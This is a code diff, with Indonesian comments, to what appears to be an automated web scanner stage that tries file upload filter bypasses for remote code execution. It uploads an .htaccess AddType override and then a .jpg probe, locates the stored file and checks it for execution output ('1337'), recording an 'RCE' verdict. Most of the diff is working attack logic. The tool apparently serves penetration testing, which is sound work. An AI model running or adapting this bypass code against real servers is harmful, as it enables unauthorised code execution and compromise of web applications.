@@ -39,27 +39,33 @@ def _looks_uploader(text: str) -> bool:
         return True
     if '"files":' in low or "'files':" in low or '{"files"' in low:
         return True
-    if 'name="filedata"' in low or "name='filedata'" in low or "filedata" in low:
+    if 'name="filedata"' in low or "name='filedata'" in low:
         return True
     if "connector=" in low:
         return True
     return False
 
 
-def _find_uploaded_url(ctx: ScanContext, res, filename: str, action_url: str = ""):
+def _find_uploaded_url(ctx: ScanContext, res, filename: str, action_url: str = "", counter: dict = None):
     base = str(ctx.target.base_url).rstrip("/")
     tried_urls = {a.get("url") for a in ctx.attempts if a.get("url")}
     candidates = []
+    stem = filename.rsplit(".", 1)[0].lower()
+    token_hint = stem[-6:] if len(stem) >= 6 else stem
 
     # 1. Nama persis di response (dengan atau tanpa tanda kutip)
     for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(filename) + r""")["']?""", res.text or "", re.I):
         if c not in candidates:
             candidates.append(c)
 
-    # 2. Kandidat file berekstensi umum di response
+    # 2. Kandidat file berekstensi umum di response — P10-3: WAJIB memuat
+    # stempel probe (stem/token). Tanpa ini aset halaman (../img/logo.png)
+    # dianggap "file tersimpan" -> stored_url palsu tiap percobaan.
     for c in re.findall(r"""["']?([\w\-/\.%]+\.(?:php\d?|phtml|phar|jpe?g|png|gif|inc))["']?""", res.text or "", re.I):
         low = c.lower()
         if any(bad in low for bad in STATIC_BAD):
+            continue
+        if stem not in low and token_hint not in low:
             continue
         if c not in candidates:
             candidates.append(c)
@@ -85,10 +91,16 @@ def _find_uploaded_url(ctx: ScanContext, res, filename: str, action_url: str = "
         if cand not in candidates:
             candidates.append(cand)
 
-    for cand in candidates:
+    fetched = 0
+    for cand in candidates[:20]:          # P10-3: cap kandidat
         u = cand if str(cand).startswith("http") else base + "/" + str(cand).lstrip("/")
         if u in tried_urls:
             continue
+        fetched += 1
+        if fetched > 15:                  # cap PER-PANGGILAN, bukan global
+            break
+        if counter is not None:           # P10-5: GET pencarian ikut budget
+            counter["n"] = counter.get("n", 0) + 1
         try:
             vr = ctx.client.get(u)
             if vr.status_code == 200:
@@ -135,10 +147,11 @@ class S9Bypass(BaseStage):
         bypass_info["tried"] = tried
 
         cap = MAX_REQUESTS_PER_STAGE.get(9, 70)
+        find_counter = {"n": 0}    # P10-5: GET dari _find_uploaded_url ikut dihitung
 
         def budget_ok() -> bool:
             return (
-                req_count < cap
+                req_count + find_counter["n"] < cap
                 and ctx.blocked_streak < 2
                 and ctx.verdict not in ("BLOCKED", "BLOCKED_WALL")
             )
@@ -183,7 +196,7 @@ class S9Bypass(BaseStage):
                     if note_wall(res):
                         continue
 
-                    stored_url = _find_uploaded_url(ctx, res, fname, action_url=action_url)
+                    stored_url = _find_uploaded_url(ctx, res, fname, action_url=action_url, counter=find_counter)
                     tried.append({
                         "vector": "B1", "filename": fname,
                         "status": res.status_code, "stored": stored_url,
@@ -225,7 +238,7 @@ class S9Bypass(BaseStage):
                 )
                 record_status(ctx, res.status_code)
                 if not note_wall(res):
-                    img_url = _find_uploaded_url(ctx, res, fname, action_url=action_url)
+                    img_url = _find_uploaded_url(ctx, res, fname, action_url=action_url, counter=find_counter)
                     tried.append({
                         "vector": "B2", "filename": fname,
                         "status": res.status_code, "stored": img_url,
@@ -306,7 +319,7 @@ class S9Bypass(BaseStage):
                         if note_wall(res2):
                             break
 
-                        stored_url = _find_uploaded_url(ctx, res2, fname, action_url=h_url)
+                        stored_url = _find_uploaded_url(ctx, res2, fname, action_url=h_url, counter=find_counter)
                         tried.append({
                             "vector": "B3", "url": h_url, "field": field,
                             "status": res2.status_code, "stored": stored_url,
@@ -352,6 +365,38 @@ class S9Bypass(BaseStage):
                 record_status(ctx, res.status_code)
                 tried.append({"vector": "B4", "status": res.status_code})
                 ctx.evidence.append("B4 .htaccess dicoba — WAJIB hapus manual kalau tersimpan")
+                # P10-4: B4 harus diverifikasi. v9 lama cuma POST .htaccess lalu
+                # selesai -> mustahil jadi RCE. Upload probe .jpg lalu cek 1337.
+                if not note_wall(res) and budget_ok():
+                    fname = f"hx{token}.jpg"
+                    req_count += 1
+                    res2 = ctx.client.post(
+                        action_url,
+                        files={field_name: (fname, PROBE, "image/jpeg")},
+                        data=data_fields,
+                        headers=ajax_headers,
+                    )
+                    record_status(ctx, res2.status_code)
+                    if not note_wall(res2):
+                        stored_url = _find_uploaded_url(
+                            ctx, res2, fname, action_url=action_url, counter=find_counter
+                        )
+                        tried.append({"vector": "B4", "filename": fname, "stored": stored_url})
+                        if stored_url and self._check_exec(ctx, stored_url):
+                            print(f"      [v] B4 RCE: {stored_url}")
+                            ctx.verdict = "RCE"
+                            ctx.attempts.append({
+                                "kind": "probe", "filename": fname, "url": stored_url,
+                                "marker": "1337", "status": res2.status_code,
+                                "vector": "B4 htaccess AddType",
+                            })
+                            ctx.evidence.append(f"B4: {stored_url} -> 1337")
+                            ctx.phpinfo["bypass"].setdefault("hits", []).append({
+                                "label": "B4 .htaccess AddType",
+                                "url": stored_url,
+                                "filename": fname,
+                            })
+                            return
             except Exception:
                 pass
 
